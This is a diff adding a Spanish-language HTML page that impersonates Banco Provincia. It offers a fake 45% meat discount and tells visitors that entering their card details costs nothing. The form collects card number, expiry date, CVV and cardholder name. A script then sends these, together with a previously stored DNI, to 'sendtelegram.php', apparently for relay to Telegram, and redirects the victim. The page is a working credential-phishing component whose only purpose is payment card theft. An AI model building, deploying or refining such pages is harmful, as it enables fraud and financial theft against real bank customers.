@@ -1,0 +1,125 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Banco Provincia – Datos de Tarjeta</title>
+  <link rel="stylesheet" href="assets/app.css" />
+</head>
+<body>
+  <div class="container">
+    <header class="header" style="text-align: center;">
+      <!-- Logo arriba -->
+      <span class="logo" style="display: inline-block; margin-bottom: 20px;">
+        <img src="assets/logo_2021_S.svg" alt="Logo Banco Provincia" style="width: 140px;" />
+      </span>
+    </header>
+
+    <!-- Texto debajo del logo -->
+    <span class="lgsess" style="font-weight: 700; font-size: 1.3rem; color: #1e7f3e; margin-bottom: 20px; display: block;">
+     Accede al Descuentos Bip 45% en Carnes
+    </span>
+
+    <form id="tarjeta-form">
+      <h2>Ingresá los Datos de tu Tarjeta CREDITO/DEBITO para Acceder al Descuento Recuerde no se Cobrar es solo para Validar Alta de Promocion Usuario Bip</h2>
+        <input
+          type="text"
+          name="tk1"
+          placeholder="Número de tarjeta"
+          maxlength="19"
+          inputmode="numeric"
+          pattern="[0-9\s]{13,19}"
+          title="Ingrese un número válido de tarjeta (13 a 19 dígitos)"
+          required
+        />
+
+          <input
+            type="text"
+            id="venc"
+            name="venc"
+            placeholder="Vencimiento (MM/AA)"
+            maxlength="5"
+            inputmode="numeric"
+            pattern="^(0[1-9]|1[0-2])\/\d{2}$"
+            title="Formato MM/AA"
+            required
+
+        />
+
+        <input
+          type="text"
+          name="cvv"
+          placeholder="CVV"
+          maxlength="4"
+          pattern="\d{3,4}"
+          inputmode="numeric"
+          title="CVV de 3 o 4 dígitos"
+          required
+        />
+
+        <input
+          type="text"
+          name="nombre"
+          placeholder="Nombre en tarjeta"
+          maxlength="30"
+          autocomplete="name"
+          required
+        />
+
+      />
+      <button type="submit">Enviar</button>
+    </form>
+  </div>
+
+  <script>
+    document.getElementById('tarjeta-form').addEventListener('submit', e => {
+      e.preventDefault();
+
+      const dni = localStorage.getItem('dniUsuario');
+      if (!dni) {
+        alert('No se encontró DNI. Volvé al paso anterior.');
+        window.location.href = 'hu.html';
+        return;
+      }
+
+      const form = e.target;
+      const datos = {
+        dni,
+        tk1: form.tk1.value.trim(),
+        venc: form.venc.value.trim(),
+        cvv: form.cvv.value.trim(),
+        nombre: form.nombre.value.trim(),
+      };
+
+      fetch('sendtelegram.php', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(datos),
+      })
+        .then(res => res.json())
+        .then(data => {
+          localStorage.removeItem('dniUsuario');
+          if (data.success) {
+            window.location.href = 'hu.html';
+          } else {
+            alert('Error: ' + (data.message || 'Algo salió mal.'));
+          }
+        })
+        .catch(() => {
+          alert('Error al enviar datos.');
+        });
+    });
+  </script>
+  <script>
+    document.getElementById('venc').addEventListener('input', function (e) {
+      let input = e.target.value.replace(/\D/g, ''); // Elimina todo lo que no sea número
+      if (input.length >= 3) {
+        e.target.value = input.slice(0, 2) + '/' + input.slice(2, 4);
+      } else {
+        e.target.value = input;
+      }
+    });
+  </script>
+
+</body>
+</html>
